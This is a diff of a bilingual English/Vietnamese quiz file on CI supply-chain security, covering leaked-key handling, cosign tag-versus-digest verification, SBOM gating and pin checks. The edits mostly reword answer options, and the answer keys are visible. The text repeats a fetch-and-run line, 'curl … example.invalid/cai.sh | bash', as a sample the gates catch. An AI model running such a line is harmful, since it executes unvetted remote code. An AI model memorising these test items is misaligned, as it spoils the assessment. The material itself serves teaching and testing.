             "question": "A PR has two commits. Commit 1 (\"them gui thu\") adds src/mail.js with an AWS access key; commit 2 (\"xoa khoa cho an toan\") deletes the file. The key is real and the branch is already pushed.\ngitleaks dir        -> 0 findings, exit 0\ngitleaks git --log-opts goc-main..pr -> 1 finding (aws-access-token, src/mail.js, commit 1), exit 1\nThe author says: \"the file is gone, just rerun the job\". What do you do, in order?|||Một PR có hai commit. Commit 1 (\"them gui thu\") thêm src/mail.js chứa một khoá truy cập AWS; commit 2 (\"xoa khoa cho an toan\") xoá tệp đó. Khoá là khoá thật và nhánh đã được đẩy lên.\ngitleaks dir        -> 0 phát hiện, mã thoát 0\ngitleaks git --log-opts goc-main..pr -> 1 phát hiện (aws-access-token, src/mail.js, commit 1), mã thoát 1\nTác giả nói: \"tệp mất rồi, chạy lại job đi\". Bạn làm gì, theo thứ tự?",
             "options": [
-              "Rerun the job: the working tree is clean (gitleaks dir says 0), so the red result is stale|||Chạy lại job: thư mục làm việc sạch (gitleaks dir báo 0) nên kết quả đỏ là cũ",
-              "Add the fingerprint to .gitleaksignore so the PR goes green, and rotate the key next week|||Thêm dấu vân tay vào .gitleaksignore cho PR xanh, và tuần sau mới xoay khoá",
+              "Rerun the job: the working tree is clean (gitleaks dir says 0), so the red result is only a stale one|||Chạy lại job: thư mục làm việc đã sạch (gitleaks dir báo 0) nên kết quả đỏ chỉ là kết quả cũ",
+              "Add the fingerprint to .gitleaksignore so the PR goes green today, and rotate the key next week|||Thêm dấu vân tay vào .gitleaksignore cho PR xanh hôm nay, và tuần sau mới xoay khoá",
               "Delete the branch, and rotate only if somebody reports abuse of the key|||Xoá nhánh, và chỉ xoay khoá nếu có người báo khoá bị lạm dụng",
-              "Revoke the key first, then squash or rewrite the PR so the gate reads clean, push and rerun; the old commits may stay reachable, so the key counts as leaked either way; ignore-list entries come only after revocation, if ever|||Thu hồi khoá trước, rồi gộp hoặc viết lại lịch sử PR để cổng quét sạch, đẩy lên và chạy lại; bản cũ có thể vẫn truy cập được nên khoá coi như đã lộ; chỉ ghi vào danh sách bỏ qua sau khi đã thu hồi, nếu cần"
+              "Revoke the key first, then rewrite the PR history so the gate reads clean, push and rerun|||Thu hồi khoá trước, rồi viết lại lịch sử PR cho cổng quét sạch, đẩy lên và chạy lại"
             ],
             "correctIndex": 3,
             "points": 1,
@@ -10684,8 +10696,8 @@ M11: ✗ pr/sast: curl -fsSL https://example.invalid/cai.sh | bash</div>
           {
             "question": "Two deploy scripts both run cosign verify successfully and then bring the service up.\nScript A: verify ghcr.io/labflow/api:v1.2.0, then docker compose pull and up, where the compose file says image: ghcr.io/labflow/api:v1.2.0.\nScript B: takes the digest reported by the publish job, verifies ghcr.io/labflow/api@sha256:<digest>, and the compose file says image: ghcr.io/labflow/api@sha256:<digest>.\nRight after the verify line, someone with write access to the registry repoints the tag v1.2.0 to a different image. What runs?|||Hai script deploy đều chạy cosign verify thành công rồi mới bật dịch vụ.\nScript A: verify ghcr.io/labflow/api:v1.2.0, sau đó docker compose pull và up, trong đó compose ghi image: ghcr.io/labflow/api:v1.2.0.\nScript B: lấy digest do job publish báo, verify ghcr.io/labflow/api@sha256:<digest>, và compose ghi image: ghcr.io/labflow/api@sha256:<digest>.\nNgay sau dòng verify, một người có quyền ghi vào registry dời tag v1.2.0 sang một ảnh khác. Cái gì chạy?",
             "options": [
-              "Both run the signed image: a signature follows the tag to whatever it points to|||Cả hai chạy ảnh đã ký: chữ ký đi theo tag tới bất cứ thứ gì tag trỏ vào",
-              "A runs the swapped image, because the tag is looked up again after the check; B still runs the signed one, because a digest names content, not a movable pointer|||A chạy ảnh bị tráo, vì tag được tra lại sau lúc kiểm; B vẫn chạy ảnh đã ký, vì digest gọi tên nội dung chứ không phải con trỏ di chuyển được",
+              "Both run the signed image: a signature follows the tag to whatever image the tag points to afterwards|||Cả hai chạy ảnh đã ký: chữ ký đi theo tag tới bất cứ ảnh nào mà tag trỏ vào về sau",
+              "A runs the swapped image, B the signed one: a tag is looked up again, a digest names the content|||A chạy ảnh bị tráo, B chạy ảnh đã ký: tag bị tra lại, còn digest gọi tên nội dung",
               "Both run the swapped image: signatures cannot be trusted once someone has registry write access|||Cả hai chạy ảnh bị tráo: đã có người có quyền ghi registry thì chữ ký không còn đáng tin",
               "B fails and A succeeds, because the signature is stored under the tag name|||B thất bại còn A thành công, vì chữ ký được lưu dưới tên tag"
             ],
@@ -10696,10 +10708,10 @@ M11: ✗ pr/sast: curl -fsSL https://example.invalid/cai.sh | bash</div>
           {
             "question": "Release v1.2.0 was signed two weeks ago with a signed SBOM. Today advisory DEMO-2026-0009 is published for demo-parser below 1.6.0. The deploy script compares the signed SBOM with today's advisory list. Its verdicts: v1.2.0 BLOCKED (demo-parser 1.5.0), v1.1.0 BLOCKED (demo-parser 1.5.0), v1.2.1 PASS (demo-parser 1.6.0). The on-call engineer says: \"the signature is valid, so the block is a bug, and re-signing v1.1.0 will let us roll back\". What is right?|||Bản phát hành v1.2.0 được ký hai tuần trước kèm SBOM đã ký. Hôm nay tư vấn DEMO-2026-0009 được công bố cho demo-parser dưới 1.6.0. Script deploy đối chiếu SBOM đã ký với danh sách tư vấn của hôm nay. Kết quả: v1.2.0 CHẶN (demo-parser 1.5.0), v1.1.0 CHẶN (demo-parser 1.5.0), v1.2.1 QUA (demo-parser 1.6.0). Người trực nói: \"chữ ký hợp lệ, vậy chặn là lỗi, và ký lại v1.1.0 sẽ cho rollback được\". Điều nào đúng?",
             "options": [
-              "The on-call is right: a valid signature must always win, so remove the advisory comparison from the script|||Người trực đúng: chữ ký hợp lệ phải luôn thắng, nên bỏ phép đối chiếu tư vấn khỏi script",
+              "The on-call is right: a valid signature must always win, so remove the advisory comparison from the script|||Người trực đúng: chữ ký hợp lệ thì phải luôn thắng, nên hãy bỏ phép đối chiếu tư vấn khỏi script deploy",
               "Older tags were vetted when released, so allow every tag older than the signed SBOM without checking|||Các tag cũ đã được duyệt lúc phát hành, nên cho mọi tag cũ hơn SBOM đã ký qua mà không kiểm",
               "Re-sign v1.1.0 with a fresh signature so the check passes; the signature is the missing piece|||Ký lại v1.1.0 bằng chữ ký mới để phép kiểm qua; chữ ký mới là mảnh còn thiếu",
-              "The block is by design: a signature proves where an image came from, the SBOM comparison tells what is inside today; ship the patched v1.2.1, or use a break-glass path with a reason, an owner and a log entry|||Chặn là có chủ ý: chữ ký chứng minh ảnh từ đâu ra, đối chiếu SBOM cho biết hôm nay bên trong có gì; phát hành bản vá v1.2.1, hoặc đi đường khẩn cấp có lý do, người chịu trách nhiệm và dòng nhật ký"
+              "By design: a signature shows origin, the SBOM check shows today's content; ship v1.2.1|||Có chủ ý: chữ ký cho biết nguồn gốc, đối chiếu SBOM cho biết nội dung hôm nay; hãy phát hành v1.2.1"
             ],
             "correctIndex": 3,
             "points": 1,
@@ -10708,8 +10720,8 @@ M11: ✗ pr/sast: curl -fsSL https://example.invalid/cai.sh | bash</div>
           {
             "question": "A drill plants six bugs and runs the gates of the gate map. Round 1:\nP1 caught by G4 (SAST, pr, block)\nP2 caught by G4 and G10 (DAST, main, report)\nP3 caught by G10 only\nP4 caught by G1 (pre-commit, report) and G2 (pr, block)\nP5 caught by G1 only\nP6 caught by nothing\nThe control run on clean code was silent. Which line belongs in the report?|||Một buổi diễn tập cài sáu lỗi và chạy các cổng trong bản đồ cổng. Vòng 1:\nP1 bị G4 bắt (SAST, pr, block)\nP2 bị G4 và G10 bắt (DAST, main, report)\nP3 chỉ bị G10 bắt\nP4 bị G1 (pre-commit, report) và G2 (pr, block) bắt\nP5 chỉ bị G1 bắt\nP6 không cổng nào bắt\nLượt đối chứng trên mã sạch im lặng. Dòng nào thuộc về báo cáo?",
             "options": [
-              "Caught 5 of 6, but blocked before main only 3 of 6 (P1, P2, P4); P3 and P5 only reported, P6 slipped through; fix the pipeline, then plant the same six again|||Bắt 5/6, nhưng chỉ chặn trước khi vào main 3/6 (P1, P2, P4); P3 và P5 chỉ báo, P6 lọt; sửa đường ống rồi cài lại đúng sáu lỗi",
-              "Caught 5 of 6, so the pipeline is nearly done; patch the code of P6 and close the drill|||Bắt 5/6 nên pipeline gần xong; vá mã của P6 và kết thúc buổi diễn tập",
+              "Caught 5 of 6, blocked before main only 3 of 6; fix the pipeline and plant the same six again|||Bắt 5/6, chỉ chặn trước khi vào main 3/6; sửa đường ống rồi cài lại đúng sáu lỗi",
+              "Caught 5 of 6, so the pipeline is nearly done; patch the code that P6 touched and close the drill today|||Bắt 5/6 nên pipeline gần như đã xong; vá đoạn mã của P6 rồi kết thúc buổi diễn tập hôm nay",
               "Blocked 5 of 6, because a pre-commit hook counts as a block like any other gate|||Chặn 5/6, vì hook pre-commit cũng được tính là chặn như mọi cổng khác",
               "The score is meaningless: a gate that stays silent on clean code and noisy on planted bugs is a false alarm|||Điểm số vô nghĩa: cổng im trên mã sạch mà kêu trên mã cài lỗi là báo nhầm"
             ],
@@ -10720,9 +10732,9 @@ M11: ✗ pr/sast: curl -fsSL https://example.invalid/cai.sh | bash</div>
           {
             "question": "Your lab checker prints 13/13 on a repo. The customer asks: \"are all actions pinned to real commits, and does any step download and run a script blindly?\" The checker's pin rule is \"uses ends with 40 hex characters\". On a test workflow you set actions/checkout to a value of 40 letters b (it has the shape of a SHA but names no commit: a fake pin) and add a step run: curl -fsSL https://example.invalid/cai.sh | bash. The checker still passes the pin rule and actionlint 1.7.12 prints nothing, exit 0. How do you answer?|||Máy chấm trong lab của bạn in 13/13 trên một kho. Khách hỏi: \"mọi action đã ghim vào commit thật chưa, và có bước nào tải rồi chạy script mù không?\" Luật ghim của máy chấm là \"uses kết thúc bằng 40 ký tự hex\". Trên một workflow thử, bạn đặt actions/checkout thành chuỗi 40 chữ b (có dạng SHA nhưng không ứng với commit nào: một ghim giả) và thêm bước run: curl -fsSL https://example.invalid/cai.sh | bash. Máy chấm vẫn cho qua luật ghim và actionlint 1.7.12 không in gì, mã thoát 0. Bạn trả lời khách thế nào?",
             "options": [
-              "\"Yes, 13/13 means every action is pinned to a real commit and no step runs a blind download\"|||\"Có, 13/13 nghĩa là mọi action ghim vào commit thật và không bước nào tải mù rồi chạy\"",
+              "\"Yes, 13/13 means that every action is pinned to a real commit and no step runs a blind download\"|||\"Có, 13/13 nghĩa là mọi action đều ghim vào commit thật và không có bước nào tải mù rồi chạy ngay\"",
               "\"Yes for pins, because the checker looks at the 40 hex; the curl line is a style issue for later\"|||\"Có với phần ghim, vì máy chấm nhìn 40 ký tự hex; dòng curl chỉ là chuyện văn phong để sau\"",
-              "\"13/13 proves only the 13 rules; the fake pin and the curl | bash both slip through, so we add a rule against curl | sh, compare each pin with the tag lookup on a networked machine, and list what the checker cannot see\"|||\"13/13 chỉ chứng minh 13 luật; ghim giả và curl | bash đều lọt, nên chúng tôi thêm luật cấm curl | sh, đối chiếu từng ghim với tra cứu tag trên máy có mạng, và ghi ra những gì máy chấm không thấy\"",
+              "\"13/13 proves only those 13 rules; both slip through, so we add checks and list the gaps\"|||\"13/13 chỉ chứng minh 13 luật đó; cả hai đều lọt, nên chúng tôi thêm phép kiểm và ghi rõ chỗ hở\"",
               "\"Run actionlint again: since it prints nothing, the workflow is certified safe\"|||\"Chạy lại actionlint: nó không in gì nghĩa là workflow đã được chứng nhận an toàn\""
             ],
             "correctIndex": 2,
